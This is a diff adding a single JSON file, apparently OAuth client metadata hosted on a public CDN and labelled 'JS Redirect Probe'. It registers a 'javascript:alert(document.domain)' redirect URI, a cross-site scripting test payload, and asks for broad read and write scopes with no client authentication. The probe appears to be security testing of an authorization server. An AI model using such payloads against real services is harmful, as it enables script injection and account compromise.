@@ -1,0 +1,1 @@
+{"client_id":"https://cdn.jsdelivr.net/gh/DevAniiii/fc-cimd@main/jsredir.json","client_name":"JS Redirect Probe","redirect_uris":["javascript:alert(document.domain)"],"grant_types":["authorization_code","refresh_token"],"response_types":["code"],"token_endpoint_auth_method":"none","scope":"personal:read company:read documents:write funding:write"}
